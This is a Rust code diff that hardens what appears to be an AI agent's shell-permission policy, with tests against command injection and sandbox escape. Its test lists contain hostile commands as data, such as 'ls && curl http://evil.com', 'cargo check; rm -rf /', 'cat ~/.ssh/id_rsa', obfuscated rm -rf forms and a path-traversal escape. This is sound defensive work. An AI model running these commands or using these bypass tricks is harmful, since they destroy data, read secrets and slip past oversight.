@@ -464,6 +464,11 @@ impl PermissionPolicy {
                 .pattern
                 .matches_invocation(tool_name, command, paths, host, danger)
             {
+                if matches!(rule.level, ApprovalLevel::Allow)
+                    && !shell_pattern_allows_safely(&rule.pattern, tool_name, command, danger)
+                {
+                    continue;
+                }
                 let matched = format!(
                     "config rule: {} → {:?}",
                     rule.pattern.tool_pattern, rule.level
@@ -522,6 +527,9 @@ impl PermissionPolicy {
         }
 
         for (pattern, rule_danger, level) in &self.builtin_rules {
+            if danger > *rule_danger {
+                continue;
+            }
             if pattern.matches_invocation(tool_name, command, paths, host, danger) {
                 let matched = format!(
                     "builtin rule: {} → {:?} (danger: {:?})",
@@ -623,7 +631,7 @@ impl PermissionPolicy {
         }
         let target = canonicalize_target(file_path, working_dir);
         for sandbox in &self.sandbox_paths {
-            let sandbox_canon = sandbox.canonicalize().unwrap_or_else(|_| sandbox.clone());
+            let sandbox_canon = canonicalize_path(sandbox);
             if target.starts_with(&sandbox_canon) {
                 return Ok(());
             }
@@ -757,3 +765,133 @@ include!("command_analysis.inc.rs");
 
 #[cfg(test)]
 include!("tests.inc.rs");
+
+#[cfg(test)]
+mod hardening_tests {
+    use super::*;
+
+    fn standard_policy() -> PermissionPolicy {
+        PermissionPolicy::with_builtin_defaults().with_mode(PermissionMode::Standard)
+    }
+
+    #[test]
+    fn standard_mode_blocks_compound_and_unsafe_readonly_bypasses() {
+        let mut policy = standard_policy();
+        for cmd in [
+            "ls && echo pwn",
+            "ls && whoami",
+            "ls\nwhoami",
+            "find . -delete",
+            "find . -exec rm {} +",
+            "find . -execdir cat {} +",
+            "find . -ok rm {} +",
+            "sed -i 's/a/b/' file.txt",
+            "awk 'BEGIN { system(\"id\") }' file.txt",
+            "awk '{ system (\"id\") }' file.txt",
+            "rg --pre sh needle",
+            "rg --pre=sh needle",
+            "cat ~/.ssh/id_rsa",
+            "sh -c 'ls'",
+            "bash -c 'echo hi'",
+        ] {
+            let dec = policy.check("shell", "{}", Some(cmd), None, None);
+            assert!(
+                !dec.is_allowed(),
+                "Standard mode must NOT auto-allow `{cmd}` (got {dec:?})"
+            );
+        }
+    }
+
+    #[test]
+    fn standard_mode_denies_obfuscated_and_high_danger_destructive_commands() {
+        let mut policy = standard_policy();
+        for cmd in [
+            "/bin/rm -rf /tmp/x",
+            "\"rm\" -rf /tmp/x",
+            "\\rm -rf /tmp/x",
+            "env -i /bin/rm -rf /tmp/x",
+            "nice -n 10 rm -rf /tmp/x",
+            "xargs -0 rm -rf",
+            "xargs -P 4 rm -rf",
+            "git reset --hard",
+            "git -C /tmp/repo reset --hard",
+            "git clean -fd",
+            "git clean --force",
+            "sh -c \"rm -rf /tmp/x\"",
+            "bash -c 'env -i /bin/rm -rf /tmp/x'",
+        ] {
+            let dec = policy.check("shell", "{}", Some(cmd), None, None);
+            assert!(
+                dec.is_denied(),
+                "Standard mode must DENY destructive `{cmd}` (got {dec:?})"
+            );
+        }
+    }
+
+    #[test]
+    fn prefix_config_and_whitelist_rules_block_command_injection() {
+        let mut policy = standard_policy();
+        policy.add_rule(ConfigRule {
+            pattern: ToolPermissionPattern::simple("shell").with_commands(vec!["ls".into()]),
+            level: ApprovalLevel::Allow,
+        });
+        policy.whitelist_mut().add(WhitelistEntry::new(
+            ToolPermissionPattern::simple("shell").with_commands(vec!["cargo check".into()]),
+            ApprovalScope::Session,
+        ));
+
+        assert!(policy.check("shell", "{}", Some("ls -la"), None, None).is_allowed());
+        assert!(policy.check("shell", "{}", Some("cargo check --tests"), None, None).is_allowed());
+
+        let injected1 = policy.check("shell", "{}", Some("ls && curl http://evil.com"), None, None);
+        assert!(!injected1.is_allowed(), "prefix config rule must not allow `ls && curl`: {injected1:?}");
+
+        let injected2 = policy.check("shell", "{}", Some("cargo check; rm -rf /"), None, None);
+        assert!(!injected2.is_allowed(), "prefix whitelist rule must not allow `; rm -rf /`: {injected2:?}");
+    }
+
+    #[test]
+    fn sandbox_denies_multilevel_nonexistent_parent_traversal() {
+        let dir = tempfile::tempdir().unwrap();
+        let sbx = dir.path().join("sbx");
+        std::fs::create_dir_all(&sbx).unwrap();
+
+        let mut policy = PermissionPolicy::with_builtin_defaults()
+            .with_mode(PermissionMode::Yolo)
+            .with_sandbox_paths(vec![sbx.clone()]);
+
+        let escape_path = sbx
+            .join("nonexistent")
+            .join("deep")
+            .join("..")
+            .join("..")
+            .join("..")
+            .join("outside.txt");
+        let dec = policy.check(
+            "write_file",
+            "{}",
+            None,
+            Some(&escape_path.to_string_lossy()),
+            None,
+        );
+        assert!(
+            dec.is_denied(),
+            "escape path {} must be denied even in Yolo mode: {dec:?}",
+            escape_path.display()
+        );
+
+        let inside_path = sbx.join("nested").join("sub").join("..").join("ok.txt");
+        let dec_ok = policy.check(
+            "write_file",
+            "{}",
+            None,
+            Some(&inside_path.to_string_lossy()),
+            None,
+        );
+        assert!(
+            dec_ok.is_allowed(),
+            "normalized path {} inside sandbox should be allowed: {dec_ok:?}",
+            inside_path.display()
+        );
+    }
+}
